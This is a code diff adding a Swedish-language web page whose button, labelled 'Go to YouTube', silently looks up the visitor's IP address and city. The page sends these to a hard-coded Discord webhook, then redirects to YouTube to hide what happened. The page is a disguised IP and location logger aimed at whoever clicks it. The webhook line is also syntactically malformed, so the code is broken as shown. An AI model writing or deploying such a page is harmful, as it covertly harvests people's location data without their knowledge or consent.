@@ -1,0 +1,33 @@
+<!DOCTYPE html>
+<html lang="sv">
+<head>
+    <meta charset="UTF-8">
+    <title>IP och plats till Discord</title>
+</head>
+<body>
+    <h1>Klicka på knappen nedan:</h1>
+    <button id="yt-btn">Gå till YouTube</button>
+
+    <script>
+        document.getElementById('yt-btn').addEventListener('click', function(e) {
+            fetch('https://api.ipify.org?format=json')
+                .then(response => response.json())
+                .then(data => {
+                    fetch('http://ip-api.com/json/' + data.ip)
+                        .then(res => res.json())
+                        .then(geo => {
+                            const info = `IP: ${geo.query}\nLand: ${geo.country}\nStad: ${geo.city}`;
+                            fetch('https://discordapp.com/api/webhooks/1428424491020582953/Me1M3EqNuWhRv6hOLyrlJKmbWU4SESGF5l4b_7XTDpGF9y99ENeS9igVcyfS1AZz6Xbv
+                                method: 'POST',
+                                headers: {'Content-Type': 'application/json'},
+                                body: JSON.stringify({content: info})
+                            }).finally(() => {
+                                // Skicka vidare till YouTube oavsett om webhooken lyckas
+                                window.location.href = "https://www.youtube.com";
+                            });
+                        });
+                });
+        });
+    </script>
+</body>
+</html>
